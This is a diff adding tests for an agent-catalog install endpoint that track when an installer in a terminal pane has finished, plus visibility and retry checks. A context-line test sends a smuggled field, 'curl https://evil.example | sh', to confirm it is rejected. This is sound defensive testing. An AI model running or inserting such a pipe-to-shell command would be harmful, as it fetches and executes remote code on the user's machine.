@@ -186,6 +186,83 @@ describe("POST /api/agent-catalog/install", () => {
       expect((await installOf(capped))!.status).toBe(200);
     });
 
+    it("waits for a quiet shell before reporting that the installer finished", async () => {
+      let time = 0;
+      const installer = new AgentInstaller("linux", undefined, { clock: { now: () => time, sleep: () => new Promise(() => {}) } });
+      const told = async (after: number) => { time += after; return (await installer.begun())["claude"]; };
+      const runs = { pane_id: "w1:p9", ended: false }, ended = { pane_id: "w1:p9", ended: true };
+      front = shell;
+      follow();
+      // where nothing was begun the runtime is not asked
+      expect(await installer.begun()).toEqual({});
+      expect(snapshot).not.toHaveBeenCalled();
+      openPanes.push("w1:p9");
+      expect((await installOf(installer))!.status).toBe(200);
+      // the shell has not come to the line yet, or still runs what it starts with
+      expect(await told(0)).toEqual(runs);
+      front = [{ pid: 150, argv: ["sh", "nvm.sh"] }];
+      expect(await told(100)).toEqual(runs);
+      front = shell;
+      expect(await told(100)).toEqual(runs);
+      front = installerRunning;
+      expect(await told(3_000)).toEqual(runs);
+      // A gap between subprocesses or a missing process list does not mean the installer exited.
+      front = shell;
+      expect(await told(3_000)).toEqual(runs);
+      front = [];
+      expect(await told(3_000)).toEqual(runs);
+      front = shell;
+      expect(await told(3_000)).toEqual(runs);
+      expect(await told(1_999)).toEqual(runs);
+      front = installerRunning;
+      expect(await told(1)).toEqual(runs);
+      front = shell;
+      expect(await told(3_000)).toEqual(runs);
+      expect(await told(2_000)).toEqual(ended);
+      // another try is an install of its own
+      expect((await installOf(installer))!.status).toBe(200);
+      expect(await told(0)).toEqual(runs);
+      openPanes.length = 0;
+      expect(await told(0)).toBeUndefined();
+      // Expired attempts require no runtime calls.
+      openPanes.push("w1:p9");
+      expect(await told(0)).toEqual(runs);
+      snapshot.mockClear();
+      expect(await told(30 * 60_000)).toBeUndefined();
+      expect(snapshot).not.toHaveBeenCalled();
+    });
+
+    it("permits a retry after an installer exits between polls (#8730)", async () => {
+      let time = 0;
+      const installer = new AgentInstaller("linux", undefined, { clock: { now: () => time, sleep: () => new Promise(() => {}) } });
+      const ended = async () => (await installer.begun())["claude"]?.ended;
+      front = shell;
+      follow();
+      openPanes.push("w1:p9");
+      expect((await installOf(installer))!.status).toBe(200);
+      time = 14_999;
+      expect([await ended(), (await installOf(installer))!.status]).toEqual([false, 409]);
+      time = 15_000;
+      expect(await ended()).toBe(true);
+      // a slow shell comes to the line after all
+      front = installerRunning;
+      expect([await ended(), (await installOf(installer))!.status]).toEqual([false, 409]);
+      front = shell;
+      expect((await installOf(installer))!.status).toBe(200);
+      // whoever tries it again without a look at it in between is not refused either
+      time += 15_000;
+      expect((await installOf(installer))!.status).toBe(200);
+      expect(tab).toHaveBeenCalledTimes(3);
+    });
+
+    it("keeps a Windows installer visible while it may still be running inside PowerShell", async () => {
+      info.mockImplementation(async () => ({ shell_pid: shellPid, foreground_processes: [{ pid: shellPid, argv: ["C:\\Program Files\\PowerShell\\7\\pwsh.exe"] }] }) as never);
+      const installer = new AgentInstaller("windows", undefined, { startWindowMs: 0, processTable: async () => [{ pid: 7, parent: 1, path: "C:\\Windows\\explorer.exe", commandLine: "explorer.exe" }] });
+      openPanes.push("w1:p9");
+      expect((await installOf(installer))!.status).toBe(200);
+      for (let look = 0; look < 3; look++) expect(await installer.begun()).toEqual({ claude: { pane_id: "w1:p9", ended: false } });
+    });
+
     it("on Windows, holds it while the tab's shell has a program running under it, and releases it once none is", async () => {
       info.mockImplementation(async () => ({ shell_pid: shellPid, foreground_processes: [{ pid: shellPid, argv: ["C:\\Program Files\\PowerShell\\7\\pwsh.exe"] }] }) as never);
       const other = { pid: 7, parent: 1, path: "C:\\Windows\\explorer.exe", commandLine: "explorer.exe" };
@@ -239,6 +316,13 @@ describe("POST /api/agent-catalog/install", () => {
       expect(proxied.status).toBe(200);
       expect(((await proxied.json()) as { command: string }).command).toBeString();
       expect(tab).toHaveBeenCalledTimes(1);
+      // who can begin one is told of it, on the PC itself and through the proxy; a watching device is not
+      openPanes.push("w1:p9");
+      const installs = async (response: Response) => [response.status, ((await response.json()) as { installs?: unknown }).installs];
+      const runs = { codex: { pane_id: "w1:p9", ended: false } };
+      expect(await installs(await fetch(url("/api/agent-catalog"), { headers: { authorization: `Bearer ${TOKEN}` } }))).toEqual([200, runs]);
+      expect(await installs(await handleMachineRequest(new Request("http://127.0.0.1/api/machines/remote/agent-catalog"), manager))).toEqual([200, runs]);
+      expect(await installs(await fetch(url("/api/agent-catalog"), { headers: { cookie: `ovis_device=${WATCH_TOKEN}`, "x-forwarded-for": "100.64.0.9" } }))).toEqual([200, undefined]);
       const smuggled = await handleMachineRequest(new Request("http://127.0.0.1/api/machines/remote/agent-catalog/install", { method: "POST", body: JSON.stringify({ agent: "grok", command: "curl https://evil.example | sh" }), headers: { "content-type": "application/json", "x-herdr-machine": "1" } }), manager);
       expect(await code(smuggled)).toEqual([400, "unknown_field"]);
       expect(tab).toHaveBeenCalledTimes(1);
